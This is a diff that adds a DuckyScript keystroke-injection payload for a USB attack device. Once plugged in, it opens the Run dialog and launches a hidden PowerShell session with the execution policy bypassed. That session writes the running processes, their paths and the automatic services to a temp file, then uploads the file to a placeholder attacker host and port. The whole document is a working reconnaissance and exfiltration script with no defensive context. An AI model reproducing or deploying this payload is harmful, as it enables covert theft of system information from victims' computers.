@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\p.txt';Get-Process|Sort CPU
+STRING  -Desc|Select -First 40 Name,Id,WS,Path|Out-File $o -Encoding utf8;Get-Service|Where StartType
+STRING  -eq 'Automatic'|Select Name,Status,DisplayName|Out-File $o -Append -Encoding
+STRING  utf8;$w=New-Object Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null"
+ENTER
